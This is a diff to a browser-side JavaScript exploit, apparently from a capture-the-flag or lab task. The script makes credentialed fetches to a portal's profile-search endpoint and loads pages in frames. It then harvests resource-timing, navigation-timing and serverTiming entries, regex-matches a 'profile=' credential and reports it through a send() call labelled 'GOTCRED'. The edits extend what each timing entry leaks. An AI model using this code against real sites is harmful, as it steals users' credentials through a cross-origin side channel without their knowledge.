@@ -9,6 +9,8 @@ function send(k,v){
   }
 }
 const stv=e=>{try{const a=e&&e.serverTiming;return a&&a.length?a.map(x=>x.name+"="+x.description):null;}catch(err){return "e:"+err;}};
+const full=e=>{if(!e)return null;const o={};for(const k of ["name","entryType","initiatorType","deliveryType","responseStatus","transferSize","encodedBodySize","decodedBodySize","nextHopProtocol","workerStart","redirectStart","responseStart","responseEnd","duration"]){try{o[k]=e[k]}catch(x){}}
+ o.st=stv(e); try{o.json=e.toJSON?Object.keys(e.toJSON()).length:null}catch(x){} return o;};
 function grab(x){const s=typeof x==="string"?x:JSON.stringify(x);
   const m=s.match(/profile=([^"',\]\s}]+)/); if(m&&!/redacted/i.test(m[1])){CRED=m[1];send("GOTCRED",CRED);} }
 async function j(u,o){const r=await fetch(u,Object.assign({credentials:"include"},o||{}));let b="";try{b=await r.text()}catch(e){}return{s:r.status,b:b.slice(0,500)};}
@@ -31,7 +33,7 @@ function dumpParentTiming(tag){
     const t=PORTAL+"/api/profile/search?username="+user;
     try{const r=await fetch(t,{credentials:"include"});await r.text();
       await new Promise(x=>setTimeout(x,250));
-      send("res:"+user,stv(performance.getEntriesByName(t).pop()));
+      send("resFULL:"+user,full(performance.getEntriesByName(t).pop()));
     }catch(e){send("fetch-err:"+user,String(e));}
     // SW-handled navigation, read from the PARENT's resource timing (same-origin URL,
     // so no Timing-Allow-Origin is involved) -- this is the comparison the notes ask for
@@ -40,10 +42,10 @@ function dumpParentTiming(tag){
       const f=await frame(u);
       await new Promise(x=>setTimeout(x,500));
       const abs=new URL(u,location.href).href;
-      send("navRT:"+user+":w"+w,stv(performance.getEntriesByName(abs).pop()));
+      send("navFULL:"+user+":w"+w,full(performance.getEntriesByName(abs).pop()));
       grab(stv(performance.getEntriesByName(abs).pop()));
-      try{const v=stv(f.contentWindow.performance.getEntriesByType("navigation")[0]);
-          send("inner:"+user+":w"+w,v); grab(v);}catch(e){send("inner-err:"+user+":w"+w,String(e).slice(0,70));}
+      try{const n0=f.contentWindow.performance.getEntriesByType("navigation")[0];
+          send("innerFULL:"+user+":w"+w,full(n0)); grab(stv(n0));}catch(e){send("inner-err:"+user+":w"+w,String(e).slice(0,70));}
     }
     dumpParentTiming(user);
     if(CRED) break;
